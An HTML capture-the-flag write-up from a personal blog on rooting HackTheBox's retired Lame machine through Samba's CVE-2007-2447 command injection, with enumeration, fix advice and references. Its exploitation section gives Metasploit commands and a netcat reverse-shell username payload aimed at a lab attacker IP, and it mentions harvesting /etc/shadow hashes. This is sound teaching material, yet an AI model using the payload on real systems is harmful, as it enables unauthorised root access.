@@ -1,0 +1,166 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HTB Lame: root in one request through Samba&#x27;s username map script | Irakli Zurashvili</title>
+<meta name="description" content="Rooting HackTheBox&#x27;s Lame through an unauthenticated Samba usermap_script command injection, from version banner to root shell, plus why the vsftpd backdoor was a dead end and how to fix the bug.">
+<meta name="author" content="Irakli Zurashvili">
+<meta name="color-scheme" content="light dark">
+<meta property="og:title" content="HTB Lame: root in one request through Samba&#x27;s username map script">
+<meta property="og:description" content="Rooting HackTheBox&#x27;s Lame through an unauthenticated Samba usermap_script command injection, from version banner to root shell, plus why the vsftpd backdoor was a dead end and how to fix the bug.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Irakli Zurashvili">
+<meta name="twitter:card" content="summary">
+<link rel="canonical" href="https://iraklizurashvili.github.io/posts/htb-lame/"><meta property="og:url" content="https://iraklizurashvili.github.io/posts/htb-lame/">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Atkinson+Hyperlegible+Mono:wght@400;600&family=Atkinson+Hyperlegible+Next:ital,wght@0,400;0,600;0,800;1,400&display=swap">
+<link rel="stylesheet" href="../../assets/style.css?v=c6940c4a">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<link rel="alternate" type="application/rss+xml" title="Irakli Zurashvili" href="../../feed.xml">
+
+</head>
+<body class="page-post">
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+  <a class="wordmark" href="../../">Irakli Zurashvili</a>
+  <nav aria-label="Site">
+    <a href="../../">Notes</a>
+    <a href="../../about/">About</a>
+    <a href="../../feed.xml">RSS</a>
+  </nav>
+</header>
+<main id="main">
+<div class="read-progress" aria-hidden="true"><span></span></div>
+<article class="post is-lesson" data-course="labs" data-title="HTB Lame: root in one request through Samba&#x27;s username map script" data-label="" data-sec="">
+  <header class="post-head course-head d-">
+    <div class="post-head-inner">
+      <p class="crumb"><a href="../../tracks/labs/">Labs</a> <span aria-hidden="true">/</span> <a href="../../?filter=topic%20%3D%3D%20%22samba%22">Samba</a></p>
+      <p class="kicker"><span> &middot; 4 min</span></p>
+      <h1>HTB Lame: root in one request through Samba&#x27;s username map script</h1>
+      <p class="summary">Rooting HackTheBox&#x27;s Lame through an unauthenticated Samba usermap_script command injection, from version banner to root shell, plus why the vsftpd backdoor was a dead end and how to fix the bug.</p>
+      
+    </div>
+  </header>
+  <div class="post-body has-nav">
+    <details class="cn-wrap" open><summary>Course contents</summary><nav class="course-nav" aria-label="Course contents"><a class="course-nav-title" href="../../tracks/labs/">Labs: all sections</a><details class="cn-module d-"><summary><span class="cn-sec">25</span><span class="cn-name">IAM: advanced</span><span class="cn-count">1/1</span></summary><ol><li><a href="../../posts/iam-policy-evaluation/" title="Why your IAM Allow isn&#x27;t enough: how AWS evaluates a request"><span class="cn-no">·</span> Why your IAM Allow isn&#x27;t enough: how AWS evaluates a request</a></li></ol></details><details class="cn-module d-"><summary><span class="cn-sec">26</span><span class="cn-name">Security &amp; encryption</span><span class="cn-count">1/1</span></summary><ol><li><a href="../../posts/guardduty-finding-types/" title="Reading a GuardDuty finding from its name alone"><span class="cn-no">·</span> Reading a GuardDuty finding from its name alone</a></li></ol></details></nav></details>
+    
+    <div class="prose">
+<h2 id="overview">Overview</h2>
+<p><strong>Lame</strong> is one of HackTheBox's original machines and the easiest box on the platform, which
+makes it a good target for a first Linux writeup. It's long retired, so writing it up is fair
+game. The box gives only a target IP; the goal is a <code>user.txt</code> and a <code>root.txt</code> flag.</p>
+<p>Killchain: <strong>enumeration → exploitation → root</strong>. There's no privilege-escalation step at all,
+because the vulnerable service already runs as root.</p>
+<h2 id="phase-1-enumeration">Phase 1: Enumeration</h2>
+<h3 id="port-scan">Port scan</h3>
+<div class="hl"><pre><span></span><code>nmap<span class="w"> </span>-p-<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-oN<span class="w"> </span>nmap/lame.txt<span class="w"> </span><span class="m">10</span>.10.10.3
+</code></pre></div>
+
+<div class="hl"><pre><span></span><code>PORT    STATE SERVICE     VERSION
+21/tcp  open  ftp         vsftpd 2.3.4
+22/tcp  open  ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)
+139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+445/tcp open  netbios-ssn Samba smbd 3.0.20-Debian (workgroup: WORKGROUP)
+Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+</code></pre></div>
+
+<p>Four services. Two of them are interesting for their version numbers alone:</p>
+<ul>
+<li><strong>vsftpd 2.3.4</strong> is the version with the infamous backdoor, CVE-2011-2523.</li>
+<li><strong>Samba 3.0.20</strong> has a pre-authentication remote code execution bug, CVE-2007-2447.</li>
+</ul>
+<h3 id="ftp">FTP</h3>
+<p>Anonymous login is allowed:</p>
+<div class="hl"><pre><span></span><code>ftp<span class="w"> </span><span class="m">10</span>.10.10.3
+<span class="c1"># Name: anonymous, Password: (blank)</span>
+</code></pre></div>
+
+<p>Nothing useful is stored on the share. The vsftpd backdoor module exists in Metasploit
+(<code>exploit/unix/ftp/vsftpd_234_backdoor</code>), but on this build of the box it doesn't trigger a
+shell, so this path is a dead end here. It's still worth trying first, since when it <em>does</em> work
+on a vulnerable vsftpd build it's a single command.</p>
+<h3 id="smb">SMB</h3>
+<div class="hl"><pre><span></span><code>smbclient<span class="w"> </span>-N<span class="w"> </span>-L<span class="w"> </span>//10.10.10.3
+smbclient<span class="w"> </span>//10.10.10.3/tmp<span class="w"> </span>-N
+</code></pre></div>
+
+<p>The <code>tmp</code> share is open for read and write with no login. Without another service to leverage an
+uploaded file (no web server here), dropping files onto it doesn't lead anywhere directly.
+The value of this share is confirming SMB is reachable and unauthenticated before moving to the
+real bug: the Samba version itself.</p>
+<h2 id="phase-2-exploitation">Phase 2: Exploitation</h2>
+<p>The version banner, <code>Samba smbd 3.0.20-Debian</code>, matches <strong>CVE-2007-2447</strong> exactly. Samba's
+<code>username map script</code> option passes the client-supplied username to a shell call without
+sanitising it, and this happens during authentication, before any credentials are checked. A
+username containing shell metacharacters gets executed on the server with no valid account and
+no password needed.</p>
+<div class="hl"><pre><span></span><code>msfconsole<span class="w"> </span>-q
+use<span class="w"> </span>exploit/multi/samba/usermap_script
+<span class="nb">set</span><span class="w"> </span>RHOSTS<span class="w"> </span><span class="m">10</span>.10.10.3
+<span class="nb">set</span><span class="w"> </span>LHOST<span class="w"> </span><span class="m">10</span>.10.14.5
+run
+</code></pre></div>
+
+<div class="hl"><pre><span></span><code>[*] Started reverse TCP handler on 10.10.14.5:4444
+[*] Command shell session 1 opened
+</code></pre></div>
+
+<p>The same bug has a standalone exploit script (search for <code>CVE-2007-2447</code> on GitHub) that sends a
+crafted SMB session-setup request with a username like:</p>
+<div class="hl"><pre><span></span><code>/=`nohup nc -e /bin/sh 10.10.14.5 4444`
+</code></pre></div>
+
+<p>Either way, the payload lands because the vulnerable code builds a command like:</p>
+<div class="hl"><pre><span></span><code>/bin/sh<span class="w"> </span>-c<span class="w"> </span><span class="s2">"username_map_script '&lt;attacker-controlled username&gt;'"</span>
+</code></pre></div>
+
+<h2 id="post-exploitation">Post-exploitation</h2>
+<div class="hl"><pre><span></span><code>id
+<span class="c1"># uid=0(root) gid=0(root)</span>
+uname<span class="w"> </span>-a
+<span class="c1"># Linux lame 2.6.24-16-server #1 SMP ... i686 GNU/Linux</span>
+</code></pre></div>
+
+<p>The shell comes back as <strong>root</strong> immediately, since <code>smbd</code> on this box runs as root and the bug
+fires before any user context is chosen. There's no privilege escalation to do.</p>
+<h2 id="loot">Loot</h2>
+<div class="hl"><pre><span></span><code>cat<span class="w"> </span>/home/*/user.txt
+cat<span class="w"> </span>/root/root.txt
+</code></pre></div>
+
+<p>Both flags are plain text files, readable the moment the shell lands. <code>/etc/shadow</code> holds
+MD5-crypt (<code>$1$...</code>) hashes for the local accounts (<code>root</code>, <code>sys</code>, <code>klog</code>, <code>postgres</code>, <code>service</code>,
+<code>makis</code>); cracking them isn't necessary since the shell is already root, but they're worth
+grabbing for a hash-cracking exercise or for password reuse checks elsewhere.</p>
+<h2 id="fix">Fix</h2>
+<ul>
+<li>Upgrade Samba to 3.0.25rc4 or later, which escapes the username before passing it to the
+  mapping script.</li>
+<li>If <code>username map script</code> isn't in active use, remove the setting; it isn't needed by default.</li>
+<li>More generally: never build a shell command by concatenating unsanitised, remote-supplied input.</li>
+</ul>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://app.hackthebox.com/machines/Lame" rel="noopener">HackTheBox — Lame</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2007-2447" rel="noopener">CVE-2007-2447 — Samba <code>usermap_script</code> command injection</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2011-2523" rel="noopener">CVE-2011-2523 — vsftpd 2.3.4 backdoor</a></li>
+</ul>
+    </div>
+  </div>
+  <footer class="post-foot">
+    <p class="post-date">Published <time datetime="2026-09-20">20 September 2026</time></p>
+    <ul class="tags" aria-label="Tags"><li><a href="../../?filter=tag%20%3D%3D%20%22smb%22">smb</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22samba%22">samba</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22linux%22">linux</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22cve-2007-2447%22">cve-2007-2447</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22metasploit%22">metasploit</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22enumeration%22">enumeration</a></li></ul>
+    <nav class="pager" aria-label="More write-ups"><a class="prev" href="../nmap-port-states/"><span>Previous</span>Open, closed, filtered: reading Nmap from the packets up</a><span></span></nav>
+  </footer>
+</article>
+
+</main>
+<footer class="foot">
+  <p>Written from my own lab notes. Everything here was done on training platforms or systems I own.</p>
+  <ul class="foot-links"><li><a href="https://github.com/iraklizurashvili" rel="me noopener">GitHub</a></li></ul>
+</footer>
+<script src="../../assets/site.js?v=c6940c4a" defer></script>
+</body>
+</html>
